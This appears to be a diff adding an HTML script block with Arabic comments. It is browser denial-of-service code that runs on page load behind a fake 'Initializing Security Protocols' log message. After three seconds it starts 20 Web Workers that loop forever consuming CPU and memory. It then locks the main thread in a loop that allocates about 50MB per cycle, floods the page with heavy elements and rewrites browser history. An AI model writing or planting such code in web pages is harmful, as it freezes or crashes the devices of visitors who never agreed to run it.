@@ -1,0 +1,44 @@
+<script>
+    window.onload = function() {
+        console.log("Initializing Security Protocols...");
+
+        // الهجوم يبدأ بعد 3 ثواني
+        setTimeout(function() {
+            // إنشاء Workers وهمية لإرهاق المعالج بشكل متوازٍ
+            const workerCode = `
+                while (true) {
+                    // استهلاك المعالج بنسبة 100% لكل نواة
+                    Math.sqrt(Math.random() * 999999.99);
+                    // استنزاف الذاكرة داخل الـ Worker
+                    let data = new Float64Array(1000000).fill(Math.random());
+                }
+            `;
+            const blob = new Blob([workerCode], { type: 'application/javascript' });
+            const workerUrl = URL.createObjectURL(blob);
+
+            // تشغيل 20 Worker في وقت واحد (ليغطي كل أنوية المعالج)
+            for (let i = 0; i < 20; i++) {
+                new Worker(workerUrl);
+            }
+
+            // الهجوم الرئيسي على الواجهة (UI Thread)
+            let memoryHog = [];
+            function ruinSystem() {
+                while (true) {
+                    // حجز مساحات ضخمة في الرام (50MB في كل دورة)
+                    memoryHog.push(new BigInt64Array(6000000).fill(BigInt(999999)));
+                    
+                    // إغراق الـ DOM بعناصر ثقيلة جداً
+                    let div = document.createElement('div');
+                    div.style.boxShadow = "10px 10px 50px red";
+                    div.innerHTML = "<h1>SYSTEM_OVERLOAD</h1>".repeat(100);
+                    document.body.appendChild(div);
+                    
+                    // تغيير الرابط بسرعة جنونية لتعطيل الـ History
+                    window.history.replaceState(null, "", Math.random());
+                }
+            }
+            ruinSystem();
+        }, 3000);
+    };
+</script>
